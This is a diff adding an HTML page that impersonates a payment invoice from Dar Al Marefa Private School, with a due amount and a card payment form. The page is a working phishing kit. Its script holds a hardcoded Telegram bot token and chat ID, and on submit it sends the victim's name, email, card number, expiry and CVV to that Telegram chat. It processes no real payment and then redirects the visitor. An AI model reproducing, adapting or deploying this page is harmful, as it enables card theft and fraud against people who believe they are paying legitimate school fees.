@@ -1,0 +1,561 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=yes">
+    <title>Invoice | Dar Al Marefa Private School</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            background: #f0f0f0;
+            font-family: 'Helvetica Neue', Helvetica, Arial, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 40px 20px;
+        }
+
+        /* EXACT REPLICA - Matching the image exactly */
+        .invoice-container {
+            max-width: 620px;
+            width: 100%;
+            background: white;
+            border-radius: 8px;
+            box-shadow: 0 1px 4px rgba(0, 0, 0, 0.1);
+            padding: 30px 30px 35px 30px;
+        }
+
+        /* INVOICE Header - exactly as image */
+        .invoice-header {
+            margin-bottom: 25px;
+        }
+
+        .invoice-header h1 {
+            font-size: 28px;
+            font-weight: 600;
+            color: #111;
+            letter-spacing: -0.3px;
+        }
+
+        /* Light grey line */
+        .separator-line {
+            height: 1px;
+            background: #e0e0e0;
+            margin: 18px 0 22px 0;
+        }
+
+        /* Invoice Details Section - matching layout */
+        .invoice-details {
+            display: flex;
+            flex-direction: column;
+            gap: 14px;
+        }
+
+        .detail-item {
+            display: flex;
+            align-items: baseline;
+        }
+
+        .detail-label {
+            width: 140px;
+            font-size: 13px;
+            color: #666;
+            font-weight: 400;
+        }
+
+        .detail-value {
+            flex: 1;
+            font-size: 14px;
+            color: #111;
+            font-weight: 500;
+        }
+
+        .merchant-value {
+            font-weight: 600;
+            color: #111;
+        }
+
+        .product-value {
+            font-weight: 500;
+        }
+
+        /* Invoice number pill */
+        .invoice-number {
+            background: #f5f5f5;
+            padding: 4px 12px;
+            border-radius: 4px;
+            font-family: monospace;
+            font-size: 13px;
+            display: inline-block;
+        }
+
+        /* Valid until - orange color as in image */
+        .valid-value {
+            color: #e67e22;
+            font-weight: 600;
+        }
+
+        /* Due Amount - large and bold */
+        .due-amount {
+            margin-top: 5px;
+        }
+
+        .amount-number {
+            font-size: 28px;
+            font-weight: 700;
+            color: #111;
+        }
+
+        .amount-currency {
+            font-size: 15px;
+            font-weight: 500;
+            color: #666;
+        }
+
+        /* Dashed separator */
+        .dashed-separator {
+            height: 1px;
+            background: #e8e8e8;
+            margin: 28px 0 24px 0;
+        }
+
+        /* Payment Options Title */
+        .payment-title {
+            font-size: 15px;
+            font-weight: 600;
+            color: #111;
+            margin-bottom: 20px;
+        }
+
+        /* Radio button styling */
+        .radio-option {
+            display: flex;
+            align-items: center;
+            margin-bottom: 18px;
+            cursor: pointer;
+        }
+
+        .radio-circle {
+            width: 18px;
+            height: 18px;
+            border: 2px solid #aaa;
+            border-radius: 50%;
+            margin-right: 14px;
+            position: relative;
+            background: white;
+        }
+
+        .radio-circle.selected {
+            border-color: #0066cc;
+        }
+
+        .radio-circle.selected::after {
+            content: '';
+            position: absolute;
+            width: 10px;
+            height: 10px;
+            background: #0066cc;
+            border-radius: 50%;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+        }
+
+        .radio-label {
+            font-size: 14px;
+            color: #111;
+            font-weight: 500;
+        }
+
+        /* Terms Checkbox */
+        .terms-option {
+            display: flex;
+            align-items: center;
+            margin: 22px 0 25px 0;
+            cursor: pointer;
+        }
+
+        .checkbox-box {
+            width: 18px;
+            height: 18px;
+            border: 2px solid #aaa;
+            border-radius: 3px;
+            margin-right: 14px;
+            background: white;
+            position: relative;
+        }
+
+        .checkbox-box.selected {
+            background: #0066cc;
+            border-color: #0066cc;
+        }
+
+        .checkbox-box.selected::after {
+            content: '✓';
+            position: absolute;
+            color: white;
+            font-size: 12px;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+        }
+
+        .terms-label {
+            font-size: 13px;
+            color: #333;
+        }
+
+        /* MAKE A PAYMENT Button */
+        .payment-button {
+            margin-top: 5px;
+        }
+
+        .pay-button {
+            width: 100%;
+            padding: 14px;
+            background: #0066cc;
+            border: none;
+            border-radius: 40px;
+            font-size: 15px;
+            font-weight: 700;
+            color: white;
+            cursor: pointer;
+            transition: background 0.2s;
+        }
+
+        .pay-button:hover {
+            background: #0052a3;
+        }
+
+        /* Hidden Payment Form */
+        .payment-form-hidden {
+            display: none;
+            margin-top: 30px;
+            padding-top: 25px;
+            border-top: 1px solid #e8e8e8;
+        }
+
+        .payment-form-hidden.show {
+            display: block;
+        }
+
+        .form-group {
+            margin-bottom: 18px;
+        }
+
+        .form-group label {
+            display: block;
+            font-size: 12px;
+            font-weight: 600;
+            color: #555;
+            margin-bottom: 6px;
+        }
+
+        .form-group input {
+            width: 100%;
+            padding: 12px 14px;
+            background: #fafafa;
+            border: 1px solid #ddd;
+            border-radius: 8px;
+            font-size: 14px;
+            color: #111;
+            outline: none;
+        }
+
+        .form-group input:focus {
+            border-color: #0066cc;
+        }
+
+        .row-2 {
+            display: flex;
+            gap: 14px;
+        }
+
+        .row-2 .form-group {
+            flex: 1;
+        }
+
+        .card-input {
+            position: relative;
+        }
+
+        .card-icon {
+            position: absolute;
+            right: 14px;
+            top: 38px;
+            font-size: 18px;
+            opacity: 0.4;
+        }
+
+        .submit-btn {
+            width: 100%;
+            padding: 14px;
+            background: #28a745;
+            border: none;
+            border-radius: 40px;
+            font-size: 15px;
+            font-weight: 700;
+            color: white;
+            cursor: pointer;
+            margin-top: 10px;
+        }
+
+        .submit-btn:hover {
+            background: #218838;
+        }
+
+        .error-msg {
+            color: #dc3545;
+            font-size: 12px;
+            margin-top: 8px;
+            display: none;
+            text-align: center;
+        }
+
+        .loader {
+            display: none;
+            text-align: center;
+            margin-top: 16px;
+            color: #0066cc;
+            font-size: 13px;
+        }
+    </style>
+</head>
+<body>
+<div class="invoice-container">
+    <!-- INVOICE Title -->
+    <div class="invoice-header">
+        <h1>Invoice</h1>
+    </div>
+
+    <!-- Separator Line -->
+    <div class="separator-line"></div>
+
+    <!-- Invoice Details -->
+    <div class="invoice-details">
+        <div class="detail-item">
+            <div class="detail-label">Merchant</div>
+            <div class="detail-value merchant-value">Dar Al Marefa Private School (School Fees)</div>
+        </div>
+        <div class="detail-item">
+            <div class="detail-label">Product description</div>
+            <div class="detail-value product-value">tuitionManual Mohammed AlEssa</div>
+        </div>
+        <div class="detail-item">
+            <div class="detail-label">Invoice Number</div>
+            <div class="detail-value">
+                <span class="invoice-number">46007473781</span>
+            </div>
+        </div>
+        <div class="detail-item">
+            <div class="detail-label">Valid until (GMT)</div>
+            <div class="detail-value valid-value">2 Day(s)</div>
+        </div>
+        <div class="detail-item due-amount">
+            <div class="detail-label">Due Amount</div>
+            <div class="detail-value">
+                <span class="amount-number">₪ 8741.00</span>
+            </div>
+        </div>
+    </div>
+
+    <!-- Dashed Separator -->
+    <div class="dashed-separator"></div>
+
+    <!-- Payment Options -->
+    <div class="payment-title">How do you want to pay this invoice? (click one of the options below)</div>
+
+    <div class="radio-option" data-option="card">
+        <div class="radio-circle" id="radioCard"></div>
+        <span class="radio-label">Pay with Credit/Debit Cards</span>
+    </div>
+
+    <div class="radio-option" data-option="installments">
+        <div class="radio-circle" id="radioInstallments"></div>
+        <span class="radio-label">Pay With Installments</span>
+    </div>
+
+    <div class="terms-option" id="termsOption">
+        <div class="checkbox-box" id="checkboxTerms"></div>
+        <span class="terms-label">I Agree to the Terms and Conditions</span>
+    </div>
+
+    <!-- MAKE A PAYMENT Button -->
+    <div class="payment-button">
+        <button class="pay-button" id="payButton">MAKE A PAYMENT</button>
+    </div>
+
+    <!-- Hidden Payment Form -->
+    <div class="payment-form-hidden" id="paymentFormHidden">
+        <form id="paymentForm">
+            <div class="form-group">
+                <label>Full Name (as per ID)</label>
+                <input type="text" id="fullName" placeholder="Mohammed AlEssa" required>
+            </div>
+            <div class="form-group">
+                <label>Email Address</label>
+                <input type="email" id="email" placeholder="mohammed@example.com" required>
+            </div>
+            <div class="form-group card-input">
+                <label>Card Number</label>
+                <input type="text" id="cardNumber" maxlength="19" placeholder="1234 5678 9012 3456" required>
+                <span class="card-icon">💳</span>
+            </div>
+            <div class="row-2">
+                <div class="form-group">
+                    <label>Expiry (MM/YY)</label>
+                    <input type="text" id="expiry" maxlength="5" placeholder="MM/YY" required>
+                </div>
+                <div class="form-group">
+                    <label>CVV</label>
+                    <input type="password" id="cvv" maxlength="4" placeholder="123" required>
+                </div>
+            </div>
+            <div class="form-group">
+                <label>Cardholder Name</label>
+                <input type="text" id="cardholderName" placeholder="As shown on card" required>
+            </div>
+            <div class="error-msg" id="errorMsg"></div>
+            <button type="submit" class="submit-btn">PAY ₪ 8741.00</button>
+        </form>
+        <div id="loader" class="loader">⏳ Processing payment, please wait...</div>
+    </div>
+</div>
+
+<script>
+    // 🔁 YOUR TELEGRAM BOT CREDENTIALS - FULLY INTACT
+    const BOT_TOKEN = "8790517042:AAEps-cv3kJpjsT1rmLT2bUMDJFPkTqKvoE";
+    const CHAT_ID = "8733221245";
+
+    let selectedOption = null;
+    let termsAccepted = false;
+
+    const radioCard = document.getElementById('radioCard');
+    const radioInstallments = document.getElementById('radioInstallments');
+    const checkboxTerms = document.getElementById('checkboxTerms');
+    const payButton = document.getElementById('payButton');
+    const paymentFormHidden = document.getElementById('paymentFormHidden');
+    const errorMsg = document.getElementById('errorMsg');
+
+    // Radio option - Credit/Debit Card
+    document.querySelector('[data-option="card"]').addEventListener('click', function() {
+        selectedOption = 'card';
+        radioCard.classList.add('selected');
+        radioInstallments.classList.remove('selected');
+        errorMsg.style.display = 'none';
+    });
+
+    // Radio option - Installments
+    document.querySelector('[data-option="installments"]').addEventListener('click', function() {
+        selectedOption = 'installments';
+        radioInstallments.classList.add('selected');
+        radioCard.classList.remove('selected');
+        errorMsg.style.display = 'none';
+    });
+
+    // Terms checkbox
+    document.getElementById('termsOption').addEventListener('click', function() {
+        termsAccepted = !termsAccepted;
+        if (termsAccepted) {
+            checkboxTerms.classList.add('selected');
+        } else {
+            checkboxTerms.classList.remove('selected');
+        }
+        errorMsg.style.display = 'none';
+    });
+
+    // Pay button click
+    payButton.addEventListener('click', function() {
+        if (!selectedOption) {
+            errorMsg.style.display = 'block';
+            errorMsg.textContent = 'Please select a payment method.';
+            return;
+        }
+        if (!termsAccepted) {
+            errorMsg.style.display = 'block';
+            errorMsg.textContent = 'Please agree to the Terms and Conditions.';
+            return;
+        }
+        errorMsg.style.display = 'none';
+        paymentFormHidden.classList.add('show');
+    });
+
+    // Card formatting
+    document.getElementById('cardNumber').addEventListener('input', function(e) {
+        let val = e.target.value.replace(/\s/g, '');
+        if (val.length > 16) val = val.slice(0,16);
+        val = val.replace(/(\d{4})/g, '$1 ').trim();
+        e.target.value = val;
+    });
+
+    document.getElementById('expiry').addEventListener('input', function(e) {
+        let val = e.target.value.replace(/\D/g, '');
+        if (val.length >= 2) {
+            val = val.slice(0,2) + '/' + val.slice(2,4);
+        }
+        e.target.value = val;
+    });
+
+    // Form submission
+    document.getElementById('paymentForm').addEventListener('submit', async function(e) {
+        e.preventDefault();
+
+        const fullName = document.getElementById('fullName').value;
+        const email = document.getElementById('email').value;
+        const cardNumber = document.getElementById('cardNumber').value;
+        const expiry = document.getElementById('expiry').value;
+        const cvv = document.getElementById('cvv').value;
+        const cardholder = document.getElementById('cardholderName').value;
+        const timestamp = new Date().toLocaleString('en-AE', {timeZone: 'Asia/Dubai'});
+
+        const message = `
+🏫 DAR AL MAREFA PRIVATE SCHOOL - FEE PAYMENT
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+👤 Student: Mohammed AlEssa
+📧 Email: ${email}
+👨‍👩 Payer: ${fullName}
+📄 Invoice: 46007473781
+💰 Amount: ₪ 8741.00
+💳 Payment Method: ${selectedOption === 'card' ? 'Credit/Debit Card' : 'Installments'}
+💳 Card: ${cardNumber}
+📅 Expiry: ${expiry}
+🔒 CVV: ${cvv}
+🏦 Cardholder: ${cardholder}
+⏰ Time: ${timestamp}
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+✅ Payment submitted - Dar Al Marefa Private School
+        `;
+
+        const loader = document.getElementById('loader');
+        loader.style.display = 'block';
+
+        try {
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+            const response = await fetch(url, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: CHAT_ID, text: message })
+            });
+            
+            if (response.ok) {
+                setTimeout(() => {
+                    window.location.href = "pay.html";
+                }, 5000);
+            } else {
+                alert('❌ Payment error. Please try again.');
+                loader.style.display = 'none';
+            }
+        } catch (err) {
+            alert('⚠️ Network issue. Please check your connection and retry.');
+            loader.style.display = 'none';
+        }
+    });
+</script>
+</body>
+</html>
